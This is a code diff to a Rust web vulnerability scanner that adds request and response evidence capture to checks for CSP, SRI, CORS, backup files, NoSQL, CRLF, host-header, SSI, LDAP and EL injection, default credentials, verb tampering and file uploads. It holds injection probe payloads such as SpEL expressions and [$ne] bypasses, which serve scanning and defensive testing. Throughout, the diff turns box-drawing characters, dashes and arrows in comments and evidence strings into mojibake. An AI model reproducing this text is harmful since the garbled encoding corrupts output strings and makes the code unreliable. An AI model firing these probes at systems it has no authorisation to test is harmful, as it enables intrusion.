+// Ã¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢Â
 // NEW PASSIVE CHECKS
-// ═══════════════════════════════════════════════════════════════════════════
+// Ã¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢Â
 
 fn check_csp_unsafe(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFinding>) {
     let Some(csp) = header_value(&page.headers, "content-security-policy") else {
@@ -4212,6 +5813,8 @@ fn check_csp_unsafe(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFin
                     evidence: format!("Wildcard (*) in {directive}: {}", sample(dir_value, 120)),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: None,
+                    evidence_response: None,
                 });
                 return;
             }
@@ -4237,6 +5840,8 @@ fn check_csp_unsafe(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFin
                 ),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: None,
+                evidence_response: None,
             });
             return;
         }
@@ -4271,38 +5876,8 @@ fn check_sri_missing(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFi
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
-                });
-                return;
-            }
-        }
-    }
-
-    if let Ok(sel) = Selector::parse("link[rel~='stylesheet'][href]") {
-        for el in doc.select(&sel) {
-            let href = el.value().attr("href").unwrap_or("");
-            if (href.starts_with("http://")
-                || href.starts_with("https://")
-                || href.starts_with("//"))
-                && !href.contains(page_host)
-                && el.value().attr("integrity").is_none()
-            {
-                findings.push(ScanFinding {
-                    id: rule.id.clone(),
-                    title: rule.title.clone(),
-                    severity: "low".to_string(),
-                    confidence: rule
-                        .confidence
-                        .clone()
-                        .unwrap_or_else(|| "high".to_string()),
-                    url: page.url.to_string(),
-                    parameter: Some("integrity".to_string()),
-                    location: format!("<link href=\"{}\">", sample(href, 80)),
-                    evidence: format!(
-                        "External stylesheet loaded without SRI: {}",
-                        sample(href, 120)
-                    ),
-                    remediation: rule.remediation.clone(),
-                    references: rule.references.clone(),
+                    evidence_request: None,
+                    evidence_response: None,
                 });
                 return;
             }
@@ -4334,6 +5909,8 @@ fn check_sourcemap_exposed(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<
                     evidence: format!("Source map reference: {pat}{}", sample(map_url, 120)),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: None,
+                    evidence_response: None,
                 });
                 return;
             }
@@ -4364,9 +5941,11 @@ fn check_debug_mode(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFin
                 url: page.url.to_string(),
                 parameter: Some((*hdr).to_string()),
                 location: "HTTP response header".to_string(),
-                evidence: format!("{hdr}: {val} — {desc}"),
+                evidence: format!("{hdr}: {val} Ã¢â‚¬â€ {desc}"),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: None,
+                evidence_response: None,
             });
             return;
         }
@@ -4405,6 +5984,8 @@ fn check_debug_mode(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFin
                 evidence: format!("{desc}: ...{}...", sample(&page.body[start..end], 150)),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: None,
+                evidence_response: None,
             });
             return;
         }
@@ -4425,10 +6006,13 @@ fn check_cors_null_passive(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<
             url: page.url.to_string(),
             parameter: Some("Access-Control-Allow-Origin".to_string()),
             location: "HTTP response header".to_string(),
-            evidence: "Access-Control-Allow-Origin: null — sandboxed iframes can bypass CORS"
-                .to_string(),
+            evidence:
+                "Access-Control-Allow-Origin: null Ã¢â‚¬â€ sandboxed iframes can bypass CORS"
+                    .to_string(),
             remediation: rule.remediation.clone(),
             references: rule.references.clone(),
+            evidence_request: None,
+            evidence_response: None,
         });
     }
 }
@@ -4474,6 +6058,8 @@ fn check_email_disclosure(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<S
             evidence: format!("Email address found: {email}"),
             remediation: rule.remediation.clone(),
             references: rule.references.clone(),
+            evidence_request: None,
+            evidence_response: None,
         });
         return;
     }
@@ -4516,15 +6102,17 @@ fn check_internal_path_disclosure(
                 evidence: format!("{desc}: ...{}...", sample(&page.body[start..end], 150)),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: None,
+                evidence_response: None,
             });
             return;
         }
     }
 }
 
-// ═══════════════════════════════════════════════════════════════════════════
+// Ã¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢Â
 // NEW ACTIVE CHECKS
-// ═══════════════════════════════════════════════════════════════════════════
+// Ã¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢ÂÃ¢â€¢Â
 
 async fn check_backup_files(
     client: &Client,
@@ -4568,7 +6156,9 @@ async fn check_backup_files(
         let Ok(resp) = client.get(probe.as_str()).send().await else {
             continue;
         };
-        if resp.status().as_u16() == 200 {
+        let status = resp.status().as_u16();
+        let headers = resp.headers().clone();
+        if status == 200 {
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
             let snippet = &body[..cap];
@@ -4588,6 +6178,8 @@ async fn check_backup_files(
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("GET", &probe, None)),
+                    evidence_response: Some(format_probe_response(status, &headers, snippet, 2000)),
                 });
                 return findings;
             }
@@ -4601,7 +6193,9 @@ async fn check_backup_files(
         let Ok(resp) = client.get(probe.as_str()).send().await else {
             continue;
         };
-        if resp.status().as_u16() == 200 {
+        let status = resp.status().as_u16();
+        let headers = resp.headers().clone();
+        if status == 200 {
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
             let snippet = &body[..cap];
@@ -4620,6 +6214,8 @@ async fn check_backup_files(
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("GET", &probe, None)),
+                    evidence_response: Some(format_probe_response(status, &headers, snippet, 2000)),
                 });
                 return findings;
             }
@@ -4652,7 +6248,7 @@ async fn check_nosql_inject(
         "unexpected token",
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -4700,6 +6296,7 @@ async fn check_nosql_inject(
             continue;
         };
         let status = resp.status().as_u16();
+        let headers = resp.headers().clone();
         let body = resp.text().await.unwrap_or_default();
         let cap = body.len().min(max_body_bytes);
         let body_str = &body[..cap];
@@ -4721,6 +6318,10 @@ async fn check_nosql_inject(
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("GET", &probe_url, None)),
+                    evidence_response: Some(format_probe_response(
+                        status, &headers, body_str, 2000,
+                    )),
                 });
                 return findings;
             }
@@ -4736,10 +6337,15 @@ async fn check_nosql_inject(
                 parameter: Some(ne_key.clone()),
                 location: "Query parameter".to_string(),
                 evidence: format!(
-                    "Possible NoSQL auth bypass: {probe_key}=nonexistent→{bl_status}, {probe_key}[$ne]=nonexistent→{status}"
+                    "Possible NoSQL auth bypass: {probe_key}=nonexistentÃ¢â€ â€™{bl_status}, {probe_key}[$ne]=nonexistentÃ¢â€ â€™{status}"
                 ),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: Some(format!(
+                    "Control: GET {}\nProbe: GET {}",
+                    baseline_url, probe_url
+                )),
+                evidence_response: Some(format_probe_response(status, &headers, body_str, 2000)),
             });
             return findings;
         }
@@ -4772,7 +6378,7 @@ async fn check_crlf_inject(
         "ref",
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -4793,25 +6399,29 @@ async fn check_crlf_inject(
             let Ok(resp) = client.get(probe_url.as_str()).send().await else {
                 continue;
             };
-            for (hname, hval) in resp.headers() {
-                if hname.as_str().eq_ignore_ascii_case(sentinel_header) {
-                    if hval.to_str().unwrap_or("").contains(sentinel_val) {
-                        findings.push(ScanFinding {
-                            id: rule.id.clone(),
-                            title: rule.title.clone(),
-                            severity: rule.severity.clone(),
-                            confidence: "high".to_string(),
-                            url: probe_url.to_string(),
-                            parameter: Some(probe_key.clone()),
-                            location: "HTTP response headers".to_string(),
-                            evidence: format!(
-                                "CRLF injection confirmed: injected header '{sentinel_header}' appeared in response via '{probe_key}={payload}'"
-                            ),
-                            remediation: rule.remediation.clone(),
-                            references: rule.references.clone(),
-                        });
-                        break 'outer;
-                    }
+            let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
+            for (hname, hval) in &headers {
+                if hname.as_str().eq_ignore_ascii_case(sentinel_header)
+                    && hval.to_str().unwrap_or("").contains(sentinel_val)
+                {
+                    findings.push(ScanFinding {
+                        id: rule.id.clone(),
+                        title: rule.title.clone(),
+                        severity: rule.severity.clone(),
+                        confidence: "high".to_string(),
+                        url: probe_url.to_string(),
+                        parameter: Some(probe_key.clone()),
+                        location: "HTTP response headers".to_string(),
+                        evidence: format!(
+                            "CRLF injection confirmed: injected header '{sentinel_header}' appeared in response via '{probe_key}={payload}'"
+                        ),
+                        remediation: rule.remediation.clone(),
+                        references: rule.references.clone(),
+                        evidence_request: Some(format_probe_request("GET", &probe_url, None)),
+                        evidence_response: Some(format_probe_response(status, &headers, "", 2000)),
+                    });
+                    break 'outer;
                 }
             }
         }
@@ -4836,6 +6446,19 @@ async fn check_host_header_inject(
         format!("{base}/forgot-password"),
     ];
 
+    // Sink patterns that indicate the reflected host is actually being used to
+    // build a URL (redirect target, link, form action, cache key) rather than
+    // merely echoed somewhere harmless like a debug/error dump.
+    let url_sink_patterns = [
+        format!("//{fake_host}"),
+        format!("href=\"http://{fake_host}"),
+        format!("href=\"https://{fake_host}"),
+        format!("src=\"http://{fake_host}"),
+        format!("src=\"https://{fake_host}"),
+        format!("action=\"http://{fake_host}"),
+        format!("action=\"https://{fake_host}"),
+    ];
+
     for target_url in &target_urls {
         for host_header in &["Host", "X-Forwarded-Host", "X-Host", "X-Original-Host"] {
             let Ok(resp) = client
@@ -4847,11 +6470,43 @@ async fn check_host_header_inject(
                 continue;
             };
             let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
+            let location = resp
+                .headers()
+                .get("location")
+                .and_then(|v| v.to_str().ok())
+                .map(|v| v.to_string());
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
             let body_str = &body[..cap];
-            if body_str.contains(fake_host) {
-                let idx = body_str.find(fake_host).unwrap_or(0);
+
+            if let Some(loc) = location.as_deref().filter(|l| l.contains(fake_host)) {
+                findings.push(ScanFinding {
+                    id: rule.id.clone(),
+                    title: rule.title.clone(),
+                    severity: rule.severity.clone(),
+                    confidence: "medium".to_string(),
+                    url: target_url.to_string(),
+                    parameter: Some((*host_header).to_string()),
+                    location: "Location header".to_string(),
+                    evidence: format!(
+                        "{host_header} reflected into redirect target (HTTP {status}): Location: {loc}"
+                    ),
+                    remediation: rule.remediation.clone(),
+                    references: rule.references.clone(),
+                    evidence_request: Some(format!(
+                        "GET {target_url}\n{host_header}: {fake_host}"
+                    )),
+                    evidence_response: Some(format_probe_response(status, &headers, body_str, 2000)),
+                });
+                return findings;
+            }
+
+            if let Some(sink) = url_sink_patterns
+                .iter()
+                .find(|p| body_str.contains(p.as_str()))
+            {
+                let idx = body_str.find(sink.as_str()).unwrap_or(0);
                 let start = idx.saturating_sub(30);
                 let end = (idx + 100).min(body_str.len());
                 findings.push(ScanFinding {
@@ -4861,13 +6516,17 @@ async fn check_host_header_inject(
                     confidence: "medium".to_string(),
                     url: target_url.to_string(),
                     parameter: Some((*host_header).to_string()),
-                    location: "HTTP response body".to_string(),
+                    location: "HTTP response body (URL sink)".to_string(),
                     evidence: format!(
-                        "{host_header} reflected in body (HTTP {status}): ...{}...",
+                        "{host_header} reflected into a link/URL sink (HTTP {status}): ...{}...",
                         sample(&body_str[start..end], 160)
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format!("GET {target_url}\n{host_header}: {fake_host}")),
+                    evidence_response: Some(format_probe_response(
+                        status, &headers, body_str, 2000,
+                    )),
                 });
                 return findings;
             }
@@ -4903,7 +6562,7 @@ async fn check_ssi_inject(
     ];
     let common_params = ["q", "search", "name", "msg", "input", "text", "comment"];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -4924,6 +6583,8 @@ async fn check_ssi_inject(
             let Ok(resp) = client.get(probe_url.as_str()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
@@ -4943,11 +6604,15 @@ async fn check_ssi_inject(
                         parameter: Some(probe_key.clone()),
                         location: "Response body".to_string(),
                         evidence: format!(
-                            "SSI injection: '{payload}' → '{sig}': ...{}...",
+                            "SSI injection: '{payload}' Ã¢â€ â€™ '{sig}': ...{}...",
                             sample(&body[start..end], 160)
                         ),
                         remediation: rule.remediation.clone(),
                         references: rule.references.clone(),
+                        evidence_request: Some(format_probe_request("GET", &probe_url, None)),
+                        evidence_response: Some(format_probe_response(
+                            status, &headers, &body, 2000,
+                        )),
                     });
                     break 'outer;
                 }
@@ -4990,7 +6655,7 @@ async fn check_ldap_inject(
         "user", "username", "email", "cn", "uid", "login", "name", "search", "q",
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -5013,6 +6678,8 @@ async fn check_ldap_inject(
             let Ok(resp) = client.get(probe_url.as_str()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
@@ -5037,6 +6704,10 @@ async fn check_ldap_inject(
                         ),
                         remediation: rule.remediation.clone(),
                         references: rule.references.clone(),
+                        evidence_request: Some(format_probe_request("GET", &probe_url, None)),
+                        evidence_response: Some(format_probe_response(
+                            status, &headers, &body, 2000,
+                        )),
                     });
                     break 'outer;
                 }
@@ -5127,6 +6798,7 @@ async fn check_default_creds(
             };
 
             let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let final_url = resp.url().to_string();
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
@@ -5148,10 +6820,20 @@ async fn check_default_creds(
                     parameter: Some(format!("{user_field}={user_val}&{pass_field}={pass_val}")),
                     location: path.to_string(),
                     evidence: format!(
-                        "Login succeeded with {user_field}='{user_val}' / {pass_field}='{pass_val}' — HTTP {status}, redirected to '{final_url}'"
+                        "Login succeeded with {user_field}='{user_val}' / {pass_field}='{pass_val}' Ã¢â‚¬â€ HTTP {status}, redirected to '{final_url}'"
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format!(
+                        "POST {}\n\n{}={}&{}=<redacted>",
+                        url, user_field, user_val, pass_field
+                    )),
+                    evidence_response: Some(format_probe_response(
+                        status,
+                        &headers,
+                        &body[..cap],
+                        2000,
+                    )),
                 });
                 return findings;
             }
@@ -5170,19 +6852,21 @@ async fn check_el_inject(
 ) -> Vec<ScanFinding> {
     let mut findings = Vec::new();
 
-    let payloads: &[(&str, &str)] = &[
-        ("${7*7}", "Spring/JSP EL"),
-        ("#{7*7}", "Unified EL / Thymeleaf"),
-        ("%24%7b7*7%7d", "URL-encoded Spring EL"),
-        ("%{7*7}", "OGNL (Struts2)"),
-        ("${T(java.lang.Math).sqrt(49)}", "Spring SpEL T()"),
+    let payloads: &[(&str, &str, &str)] = &[
+        ("${7777*7777}", "Spring/JSP EL", "60481729"),
+        ("#{7777*7777}", "Unified EL / Thymeleaf", "60481729"),
+        ("%{7777*7777}", "OGNL (Struts2)", "60481729"),
+        (
+            "${T(java.lang.Math).multiplyExact(7777,7777)}",
+            "Spring SpEL T()",
+            "60481729",
+        ),
     ];
-    let result_49 = "49";
     let common_params = [
         "q", "search", "name", "input", "text", "value", "msg", "template",
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -5192,33 +6876,33 @@ async fn check_el_inject(
             cases.push((url.clone(), pairs.clone(), k.clone()));
         }
     }
-    for param in &common_params {
-        cases.push((base_url.clone(), vec![], (*param).to_string()));
-    }
+    append_common_param_cases(&mut cases, base_url, crawled_urls, &common_params, 8, 5);
     cases.truncate(20);
 
     'outer: for (url, orig_pairs, probe_key) in &cases {
-        let baseline_url = build_probe_url(url, orig_pairs, probe_key, "el_baseline");
+        let baseline_url = build_probe_url(url, orig_pairs, probe_key, "rulescan_el_baseline");
         let Ok(bl) = client.get(baseline_url.as_str()).send().await else {
             continue;
         };
         let bl_body = bl.text().await.unwrap_or_default();
-        if bl_body.contains(result_49) {
-            continue;
-        }
 
-        for (payload, engine) in payloads {
+        for (payload, engine, expected_result) in payloads {
+            if bl_body.contains(expected_result) {
+                continue;
+            }
             let probe_url = build_probe_url(url, orig_pairs, probe_key, payload);
             let Ok(resp) = client.get(probe_url.as_str()).send().await else {
                 continue;
             };
+            let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let Ok(bytes) = resp.bytes().await else {
                 continue;
             };
             let cap = bytes.len().min(max_body_bytes);
             let body = String::from_utf8_lossy(&bytes[..cap]);
-            if body.contains(result_49) {
-                let idx = body.find(result_49).unwrap_or(0);
+            if body.contains(expected_result) && !body.contains(payload) {
+                let idx = body.find(expected_result).unwrap_or(0);
                 let start = idx.saturating_sub(40);
                 let end = (idx + 80).min(body.len());
                 findings.push(ScanFinding {
@@ -5230,11 +6914,13 @@ async fn check_el_inject(
                     parameter: Some(probe_key.clone()),
                     location: "Query parameter".to_string(),
                     evidence: format!(
-                        "EL injection ({engine}): '{payload}' evaluated to {result_49}: ...{}...",
+                        "EL injection ({engine}): '{payload}' evaluated to {expected_result}: ...{}...",
                         sample(&body[start..end], 160)
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("GET", &probe_url, None)),
+                    evidence_response: Some(format_probe_response(status, &headers, &body, 2000)),
                 });
                 break 'outer;
             }
@@ -5265,20 +6951,21 @@ async fn check_cors_null_active(
             continue;
         };
 
-        let acao = resp
-            .headers()
+        let status = resp.status().as_u16();
+        let headers = resp.headers().clone();
+        let acao = headers
             .get("access-control-allow-origin")
             .and_then(|v| v.to_str().ok())
             .unwrap_or("")
             .to_lowercase();
-        let acac = resp
-            .headers()
+        let acac = headers
             .get("access-control-allow-credentials")
             .and_then(|v| v.to_str().ok())
             .unwrap_or("")
             .to_lowercase();
 
         if acao.trim() == "null" {
+            let body = response_text(resp, 2000).await;
             findings.push(ScanFinding {
                 id: rule.id.clone(),
                 title: rule.title.clone(),
@@ -5288,10 +6975,12 @@ async fn check_cors_null_active(
                 parameter: Some("Origin: null".to_string()),
                 location: "Access-Control-Allow-Origin header".to_string(),
                 evidence: format!(
-                    "Server reflects null origin — ACAO: null, ACAC: {acac}. Sandboxed iframes can make credentialed requests."
+                    "Server reflects null origin Ã¢â‚¬â€ ACAO: null, ACAC: {acac}. Sandboxed iframes can make credentialed requests."
                 ),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: Some(format!("GET {url}\nOrigin: null")),
+                evidence_response: Some(format_probe_response(status, &headers, &body, 2000)),
             });
             return findings;
         }
@@ -5320,7 +7009,10 @@ async fn check_verb_tamper(
         "/users",
         "/api/users",
     ];
-    let tamper_methods = ["HEAD", "OPTIONS", "POST", "PUT", "PATCH", "DELETE", "TRACE"];
+    // OPTIONS is excluded: frameworks routinely answer CORS preflight OPTIONS
+    // requests with 200 ahead of auth middleware, so a bare 200 there doesn't
+    // indicate the resource itself is reachable.
+    let tamper_methods = ["HEAD", "POST", "PUT", "PATCH", "DELETE", "TRACE"];
 
     for path in &candidate_paths {
         let mut url = base_url.clone();
@@ -5343,8 +7035,14 @@ async fn check_verb_tamper(
                 continue;
             };
             let alt_status = resp.status().as_u16();
+            let headers = resp.headers().clone();
+            let body = response_text(resp, 2000).await;
+            let body_len = body.len();
 
-            if alt_status == 200 {
+            // A bare 200 with a trivial/empty body (e.g. a HEAD stub or a
+            // no-content handler) is weak evidence the resource is actually
+            // reachable; require some real content back.
+            if alt_status == 200 && body_len > 20 {
                 findings.push(ScanFinding {
                     id: rule.id.clone(),
                     title: rule.title.clone(),
@@ -5354,10 +7052,17 @@ async fn check_verb_tamper(
                     parameter: Some((*method_str).to_string()),
                     location: "HTTP method".to_string(),
                     evidence: format!(
-                        "Verb tampering: GET→{get_status} (blocked), {method_str}→{alt_status} (accessible)"
+                        "Verb tampering: GET->{get_status} (blocked), {method_str}->{alt_status} with {body_len}B body (accessible)"
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request(method_str, &url, None)),
+                    evidence_response: Some(format_probe_response(
+                        alt_status,
+                        &headers,
+                        &body,
+                        2000,
+                    )),
                 });
                 return findings;
             }
@@ -5443,6 +7148,7 @@ async fn check_file_upload(
             };
 
             let status = resp.status().as_u16();
+            let headers = resp.headers().clone();
             let body = resp.text().await.unwrap_or_default();
             let cap = body.len().min(max_body_bytes);
             let body_str = &body[..cap];
@@ -5458,10 +7164,16 @@ async fn check_file_upload(
                         parameter: Some(format!("file={filename}")),
                         location: endpoint.path().to_string(),
                         evidence: format!(
-                            "CRITICAL: Uploaded {ext} file executed by server — RCE likely. Marker '{execution_marker}' returned in response."
+                            "CRITICAL: Uploaded {ext} file executed by server Ã¢â‚¬â€ RCE likely. Marker '{execution_marker}' returned in response."
                         ),
                         remediation: rule.remediation.clone(),
                         references: rule.references.clone(),
+                        evidence_request: Some(format!(
+                            "POST {}\nContent-Type: multipart/form-data\n\nfile={filename}\n{}",
+                            endpoint,
+                            sample(content, 500)
+                        )),
+                        evidence_response: Some(format_probe_response(status, &headers, body_str, 2000)),
                     });
                     return findings;
                 }
@@ -5482,6 +7194,12 @@ async fn check_file_upload(
                             ),
                             remediation: rule.remediation.clone(),
                             references: rule.references.clone(),
+                            evidence_request: Some(format!(
+                                "POST {}\nContent-Type: multipart/form-data\n\nfile={filename}\n{}",
+                                endpoint,
+                                sample(content, 500)
+                            )),
